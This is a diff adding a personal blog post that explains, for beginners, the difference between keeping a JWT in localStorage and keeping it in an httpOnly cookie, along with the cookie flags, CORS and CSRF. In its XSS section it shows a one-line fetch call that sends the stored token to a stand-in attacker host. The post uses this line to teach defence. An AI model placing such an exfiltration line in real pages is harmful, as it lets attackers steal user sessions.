@@ -1,0 +1,245 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>JWT in localStorage vs httpOnly Cookies, Explained for Someone New to Cookies | Faris Fauzi</title>
+  <meta name="description" content="A beginner-friendly explanation of storing a JWT in localStorage versus an httpOnly cookie: who holds the token, what HttpOnly protects, and what changes in your code." />
+  <link rel="stylesheet" href="../style.css" />
+  <link rel="stylesheet" href="../mediaqueries.css" />
+  <link rel="icon" type="image/jpg" href="../assets/chillguy.jpg" />
+</head>
+
+<body>
+  <nav id="desktop-nav">
+    <div class="logo">
+      <img id="banner" src="../assets/chillguy.jpg" alt="Logo" class="banner">
+      Faris Fauzi
+    </div>
+    <div>
+      <ul class="nav-links">
+        <li><a href="../index.html#about">About</a></li>
+        <li><a href="../index.html#experience">Experience</a></li>
+        <li><a href="../index.html#projects">Projects</a></li>
+        <li><a href="index.html">Blog</a></li>
+        <li><a href="../index.html#contact">Contact</a></li>
+      </ul>
+    </div>
+    <div class="container">
+      <label class="cl-switch">
+        <input id="darkModeToggle" type="checkbox">
+        <span></span>
+      </label>
+    </div>
+  </nav>
+
+  <nav id="hamburger-nav">
+    <div class="logo">Faris Fauzi</div>
+    <div class="hamburger-menu">
+      <div class="hamburger-icon" onclick="toggleMenu()">
+        <span></span>
+        <span></span>
+        <span></span>
+      </div>
+      <div class="menu-links">
+        <li><a href="../index.html#about">About</a></li>
+        <li><a href="index.html">Blog</a></li>
+        <li><a href="../index.html#contact">Contact</a></li>
+      </div>
+    </div>
+  </nav>
+
+  <main class="post">
+    <a class="back" href="index.html">&larr; All posts</a>
+    <h1>JWT in localStorage vs httpOnly Cookies, Explained for Someone New to Cookies</h1>
+    <p class="meta"><time datetime="2026-07-21">July 21, 2026</time> · 7 min read</p>
+
+    <p>
+      For most of my time as a developer, I did authentication the same way. The user logs in, the API
+      returns a JWT, the frontend puts it in <code>localStorage</code>, and every request sends it as
+      <code>Authorization: Bearer ...</code>. It works, and most tutorials teach it.
+    </p>
+    <p>
+      Then someone asked whether we should move the token into an <strong>httpOnly cookie</strong>. I realised
+      I didn't really understand cookies. So I asked every beginner question I had, one at a time. This post
+      is those questions and the answers, in the order I needed them.
+    </p>
+
+    <h2>"What's the actual difference?"</h2>
+    <p>The short answer: <strong>who holds the token.</strong></p>
+    <ul>
+      <li><strong>localStorage:</strong> your JavaScript holds it. Your code reads it and attaches it to requests.</li>
+      <li><strong>httpOnly cookie:</strong> the browser holds it, and your JavaScript can't read it at all.</li>
+    </ul>
+    <p>
+      The analogy that made it click for me was a hotel key card. With localStorage, the card is on the table
+      in your room. You can pick it up whenever you want, but so can anyone who gets into the room. With an
+      httpOnly cookie, the doorman holds the card and opens the door for you. You never touch it, so nobody in
+      your room can steal it.
+    </p>
+
+    <h2>"How does the localStorage way work?"</h2>
+    <ol>
+      <li>The user logs in, and the API returns the token in the response body: <code>{ "token": "eyJ..." }</code></li>
+      <li>The frontend saves it: <code>localStorage.setItem("authToken", token)</code></li>
+      <li>On every request, an interceptor reads it and adds <code>Authorization: Bearer eyJ...</code></li>
+    </ol>
+    <p>
+      The risk is <strong>XSS</strong> (cross-site scripting), when an attacker gets their own script to run on
+      your page. That could happen through a bug in your code, a compromised npm package, or a third-party
+      script you load. Once their script is running, one line steals the token:
+    </p>
+<pre><code>fetch("https://evil.example?t=" + localStorage.getItem("authToken"))</code></pre>
+    <p>
+      Now the attacker has your user's token on their own machine and can use it until it expires.
+    </p>
+
+    <h2>"So how does a cookie get stored?"</h2>
+    <p>This part was new to me: <strong>you don't write any code to store it.</strong></p>
+    <p><strong>1. The server sends it in a response header</strong>, not in the body:</p>
+<pre><code>HTTP/1.1 200 OK
+Set-Cookie: token=eyJ...; HttpOnly; Secure; SameSite=Strict; Path=/; Max-Age=1800</code></pre>
+    <p>
+      <strong>2. The browser saves it</strong> in its own cookie storage, tied to the API's domain.
+    </p>
+    <p>
+      <strong>3. The browser attaches it automatically</strong> to later requests to that domain:
+    </p>
+<pre><code>GET /api/profile
+Cookie: token=eyJ...</code></pre>
+    <p>
+      So a cookie is just a small piece of data the browser stores. The JWT is the thing being stored, and the
+      cookie is the container. The JWT itself doesn't change at all.
+    </p>
+
+    <h2>"Why can't JavaScript read it?"</h2>
+    <p>
+      Because the browser refuses to give it out. The cookie isn't encrypted. The browser just follows the
+      rule set by the <code>HttpOnly</code> flag.
+    </p>
+    <p>
+      JavaScript can't open the browser's cookie storage directly. It has to ask through
+      <code>document.cookie</code>, and the browser decides what to return:
+    </p>
+<pre><code>Set-Cookie: lang=en
+Set-Cookie: token=eyJ...; HttpOnly
+
+// later, on the page:
+document.cookie   // "lang=en"   (token is left out)</code></pre>
+    <p>
+      <strong>"Then how can the browser still send it?"</strong> Sending requests is the browser's own job.
+      When you call <code>fetch()</code>, your code only says "send this request". The browser adds the
+      <code>Cookie</code> header itself, <em>after</em> your code has handed the request over. Your code never
+      sees it.
+    </p>
+
+    <h2>"If JavaScript can't read it, how do I send it as a Bearer token?"</h2>
+    <p>
+      You don't. <strong>The cookie replaces the Bearer header.</strong> Your frontend just tells the browser to
+      include cookies:
+    </p>
+<pre><code>// before: read the token and attach it yourself
+const token = localStorage.getItem("authToken");
+req.clone({ setHeaders: { Authorization: `Bearer ${token}` } });
+
+// after: let the browser attach the cookie
+req.clone({ withCredentials: true });           // Angular HttpClient
+fetch(url, { credentials: "include" });         // plain fetch</code></pre>
+
+    <h2>"But can the server still decode the JWT?"</h2>
+    <p>
+      Yes. <code>HttpOnly</code> only restricts JavaScript <em>in the browser</em>. The server receives the
+      cookie as plain text in the request header, so it reads the JWT, checks the signature and decodes it
+      exactly like before:
+    </p>
+<pre><code>Browser  -- Cookie: token=eyJ... -->  API
+                                       1. take the JWT from the cookie   &lt;- only this changes
+                                       2. verify signature and expiry
+                                       3. set req.user and continue</code></pre>
+    <p>
+      In practice the API reads from both places for a while, <code>bearerToken ?? cookieToken</code>, so
+      mobile apps and other clients that use Bearer headers keep working. One small gotcha: some frameworks,
+      like Express, don't parse cookies by default, so you need something like <code>cookie-parser</code>.
+    </p>
+
+    <h2>"So a cookie is just storage that can be made secure with HttpOnly?"</h2>
+    <p>
+      Almost. Both localStorage and cookies are browser storage, but <strong>only cookies can have the
+      HttpOnly flag</strong>. localStorage can't, because it's designed for JavaScript. If JavaScript couldn't
+      read it, it would be useless, since the browser never sends localStorage to the server by itself.
+    </p>
+    <p>
+      But HttpOnly makes the token <em>safer from scripts</em>. It doesn't make it fully secure. Each cookie
+      flag covers a different threat:
+    </p>
+    <ul>
+      <li><strong><code>HttpOnly</code>:</strong> a script can't steal the JWT.</li>
+      <li><strong><code>Secure</code>:</strong> the cookie is only sent over HTTPS.</li>
+      <li><strong><code>SameSite</code></strong>, plus an <code>Origin</code> check on the server: another site can't make requests as your user (CSRF).</li>
+      <li><strong>Safe code and a Content-Security-Policy:</strong> stop the malicious script from running in the first place.</li>
+    </ul>
+    <p>
+      That last point matters. If a malicious script runs on your page, it can still <em>make requests as the
+      user</em> while the page is open, because the browser will attach the cookie for it. HttpOnly stops the
+      token from being <em>taken away</em> and used later. It doesn't stop XSS itself.
+    </p>
+
+    <h2>"Is it worth switching?"</h2>
+    <p>
+      For most apps that handle real user data, yes, but as planned work, not an emergency. Moving to
+      cookies means touching both sides:
+    </p>
+    <ul>
+      <li><strong>The API</strong> sets the cookie at login, clears it at logout, and renews it on refresh.</li>
+      <li>
+        <strong>CORS</strong> can't use <code>*</code> anymore. Browsers reject credentials with a wildcard
+        origin, so you need an explicit allowlist with <code>credentials: true</code>.
+      </li>
+      <li><strong>CSRF protection</strong>, because cookies are sent automatically.</li>
+      <li>
+        <strong>The frontend</strong> stops reading the token. Anything that used to decode it, like getting
+        the user's ID, now has to get that information from the API instead.
+      </li>
+    </ul>
+    <p>
+      It's a day or two of work plus testing, not a rewrite. The question to ask is: if a script ever runs on
+      this page, do I want it to be able to walk away with the user's session? If the answer is no, use
+      cookies.
+    </p>
+
+    <h2>The one-paragraph version</h2>
+    <p>
+      localStorage and cookies both store data in the browser. With localStorage, your JavaScript reads the
+      JWT and sends it, so any script on the page can steal it too. With an <code>HttpOnly</code> cookie, the
+      server sets it, the browser stores it and sends it automatically, and JavaScript can't read it, so a
+      malicious script can't steal it. Add <code>Secure</code> and <code>SameSite</code>, lock down CORS, and
+      keep preventing XSS, because HttpOnly protects the token, not the page.
+    </p>
+
+    <p><a class="back" href="index.html">&larr; Back to all posts</a></p>
+  </main>
+
+  <footer>
+    <p>Copyright &#169; 2026 Faris</p>
+  </footer>
+
+  <script>
+    const toggle = document.getElementById('darkModeToggle');
+    const banner = document.getElementById('banner');
+    function setDark(on) {
+      document.body.classList.toggle('dark-mode', on);
+      toggle.checked = on;
+      banner.src = on ? '../assets/batman.png' : '../assets/chillguy.jpg';
+      localStorage.setItem('dark', on ? '1' : '0');
+    }
+    setDark(localStorage.getItem('dark') === '1');
+    toggle.addEventListener('change', () => setDark(toggle.checked));
+    function toggleMenu() {
+      document.querySelector('.menu-links').classList.toggle('open');
+      document.querySelector('.hamburger-icon').classList.toggle('open');
+    }
+  </script>
+</body>
+
+</html>
